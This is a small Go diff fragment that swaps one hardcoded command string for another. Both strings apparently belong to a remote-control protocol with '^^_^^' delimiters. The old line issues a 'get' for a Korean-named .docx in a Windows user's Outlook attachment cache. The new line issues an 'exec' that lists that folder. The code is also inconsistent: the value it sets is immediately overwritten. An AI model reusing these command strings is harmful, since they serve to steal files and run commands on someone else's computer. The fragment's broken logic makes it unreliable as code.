@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`c:\Users\master\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\G8ZHRGL8\리명일선생님앞-2017.11.1.docx`^^_^^"
+                center = "^^_^^`exec`dir c:\Users\master\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\G8ZHRGL8\`^^_^^"
 		center = pos
 		
 		
